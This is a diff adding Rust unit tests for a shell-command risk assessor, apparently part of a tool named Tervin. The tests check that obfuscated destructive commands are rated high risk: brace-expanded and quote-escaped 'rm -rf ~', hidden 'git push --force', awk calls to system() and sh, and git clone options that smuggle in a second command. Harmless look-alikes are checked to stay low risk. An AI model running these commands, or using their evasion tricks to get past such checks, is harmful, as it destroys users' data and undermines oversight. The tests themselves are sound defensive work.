+            "if true; then case x in x) rm -rf ~;; esac; fi",
+            "{rm,} -rf ~",
+            "{/bin/rm,} -rf ~",
+            "env {rm,} -rf ~",
+            "r{m,} -rf ~",
+            "find . -type f -exec {} \\;",
+            "git $'push' --force",
+            "git $'\\x70ush' --force",
+            "bash -c \"git \\$'push' --force\"",
+            "rm -rf $'~'",
+        ] {
+            at_least_high(cmd);
+        }
+    }
+
+    #[test]
+    fn a_brace_or_a_dollar_quote_that_names_no_command_is_left_alone() {
+        for cmd in [
+            "find . -name '*.o' -exec ls {} \\;",
+            "xargs -I{} echo {} < list",
+            "git stash show stash@{0}",
+            "echo ${HOME}",
+            "mkdir -p src/{a,b}",
+            "cp notes.{txt,bak}",
+            "curl -d '{\"a\": 1, \"b\": [2, 3]}' http://localhost:3000",
+            "{ ls; }",
+            // A one-character delimiter is what `$'…'` is ordinarily written for.
+            "sort -t $'\\t' -k2 table.tsv",
+            "echo \"it's $'not' a quote here\"",
+        ] {
+            assert_eq!(assess(cmd).level, RiskLevel::Low, "{cmd}");
+        }
+    }
+
+    #[test]
+    fn awk_is_asked_about_for_what_starts_a_program_and_not_for_a_regex_or_a_file() {
+        // Low before awk's code was read at all, and nothing in them starts a program.
+        for cmd in [
+            "awk '/a|b/ {print $1}' file",
+            "awk '{print $1}' system.log",
+            "awk '$1 ~ /x|y/ || $2 == \"a|b\" {n++} END {print n/2}' file",
+            "awk '{ getline line < \"other\"; print line } # a | b' file",
+            "awk -e '{print $1}' getline.txt",
+            "awk -F'|' '{n = split($2, parts, /|/); print n / 2}' file",
+        ] {
+            assert_eq!(assess(cmd).level, RiskLevel::Low, "{cmd}");
+        }
+        for cmd in [
+            "awk 'BEGIN{system(\"rm -rf ~\")}'",
+            "awk 'BEGIN { system (\"id\") }'",
+            "awk '{print | \"sh\"}'",
+            "awk -v c=sh '{print | c}' file",
+            "awk 'BEGIN{\"date\" | getline d}'",
+            "awk 'BEGIN{\"date\" |& getline d}'",
+            // A division is not the start of a regex that would hide the pipe.
+            "awk '{x = $1/2; print | \"sh\"; y = x/2}' file",
+            "awk '{x = n++ / 2; print | \"sh\"; y = x / 2}' file",
+            "awk -e 'BEGIN{system(\"id\")}' file",
+            "awk --source='BEGIN{system(\"id\")}' file",
+            // A program in a file is one Tervin has not read.
+            "awk -f prog.awk file",
+        ] {
+            at_least_high(cmd);
+        }
+    }
+
+    #[test]
+    fn git_configuration_is_read_where_git_reads_it_and_nowhere_else() {
+        at_least_high("git -c core.editor=vim commit");
+        // After `commit`, `-c <commit>` reuses that commit's message and sets nothing.
+        for cmd in ["git commit -c core.editor=vim", "git commit -c HEAD"] {
+            assert_eq!(assess(cmd).level, RiskLevel::Low, "{cmd}");
+        }
+        // `clone` is the subcommand whose own `-c` is configuration, in force for its
+        // fetch.
+        for cmd in [
+            "git clone -c core.sshCommand='rm -rf x; ssh' ssh://host/repo",
+            "git clone --config core.sshCommand=./x ssh://host/repo",
+            "git clone --config=core.fsmonitor=./x https://host/repo",
+        ] {
+            at_least_high(cmd);
+        }
+        as_risky_as(
+            "git clone -c core.sshCommand='rm -rf ~; ssh' ssh://host/repo",
+            "rm -rf ~",
+        );
+        assert_eq!(
+            assess("git clone -c core.autocrlf=false https://host/repo").level,
+            RiskLevel::Low
         );
     }
 
